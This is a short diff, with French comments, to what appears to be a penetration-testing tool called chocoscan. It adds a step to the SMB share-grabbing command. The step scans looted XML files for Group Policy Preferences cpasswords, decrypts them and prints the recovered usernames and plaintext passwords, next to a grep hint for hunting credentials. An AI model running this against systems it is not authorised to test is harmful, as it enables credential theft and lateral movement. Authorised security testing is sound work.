@@ -28,7 +28,7 @@ import subprocess
 import sys
 from pathlib import Path
 
-from chocoscan import loot, winsupport
+from chocoscan import gpp, loot, winsupport
 
 # Un seul appel smbclient peut traîner si l'hôte filtre : on borne chaque commande.
 CALL_TIMEOUT = 45
@@ -292,6 +292,7 @@ def cmd_smb_grab(args) -> None:
     total_files = total_bytes = skipped_big = 0
     interesting: list[str] = []
     taken: set[str] = set()     # « é.txt » et « è.txt » deviennent tous deux « _.txt »
+    gpp_found: list[dict] = []
 
     try:
         for sh in targets:
@@ -324,6 +325,14 @@ def cmd_smb_grab(args) -> None:
                     if tag:
                         interesting.append(rel)
                     print(f"      ↓ {f['remote']}  ->  loot/{rel}{tag}", flush=True)
+                    if dest.suffix.lower() == ".xml":
+                        try:
+                            hits = gpp.find_cpasswords(dest.read_text(errors="ignore"))
+                        except OSError:
+                            hits = []
+                        for h in hits:
+                            h["file"] = rel
+                            gpp_found.append(h)
             for f in big:
                 print(f"      ⏭ {f['remote']} ignoré ({f['size'] // (1024 * 1024)} Mo > {args.max_mb} Mo, "
                       "relance avec --max-mb plus haut)", flush=True)
@@ -338,3 +347,5 @@ def cmd_smb_grab(args) -> None:
         print(f"[+] À regarder en premier ({len(interesting)}) : " + ", ".join(interesting[:15]), flush=True)
     elif total_files:
         print("Pense à y chercher des identifiants : grep -riE 'pass|pwd|secret|user' loot/smb/", flush=True)
+    for h in gpp_found:
+        print(f"[GPP] cpassword déchiffré ({h['file']}) : user={h['user']} password={h['password']}", flush=True)
